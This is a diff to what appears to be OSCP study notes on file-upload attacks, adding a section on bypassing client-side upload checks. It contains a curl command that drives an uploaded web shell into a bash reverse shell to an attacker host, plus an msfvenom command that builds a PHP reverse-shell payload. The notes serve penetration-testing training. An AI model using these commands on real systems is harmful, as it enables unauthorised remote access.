@@ -54,6 +54,19 @@ A web shell body and ASPX/JSP variants are in the [[OSCP/Reference/Shells#Web Sh
 curl "http://<RHOST>/uploads/shell.php?c=bash+-c+'bash+-i+>%26+/dev/tcp/<LHOST>/<LPORT>+0>%261'"
 ```
 
+## Bypassing client-side validation
+
+Many apps validate the file only in front-end JavaScript (an `accept=".jpg,.png"` input, or an `onchange="checkFile(this)"` handler). The check never reaches the server, so bypass it:
+
+- Intercept the upload in Burp and change `filename=` (and `Content-Type`, if checked) to your payload after the browser's own check has passed.
+- Or disable the check in the browser: open the page inspector, drop the `onchange`/`accept` attributes, or redefine the validation function in the console.
+
+Confirm the real back-end language first so the web shell matches it (`.php`, `.aspx`, `.jsp`): read response headers, visible extensions, or Wappalyzer, then probe `index.php` / `index.aspx` / etc.
+
+```bash
+msfvenom -p php/reverse_php LHOST=<LHOST> LPORT=<LPORT> -f raw > reverse.php   # quick PHP reverse shell to upload
+```
+
 ## Reusable patterns
 
 | Pattern                                               | Prerequisites to prove                                                                                    |
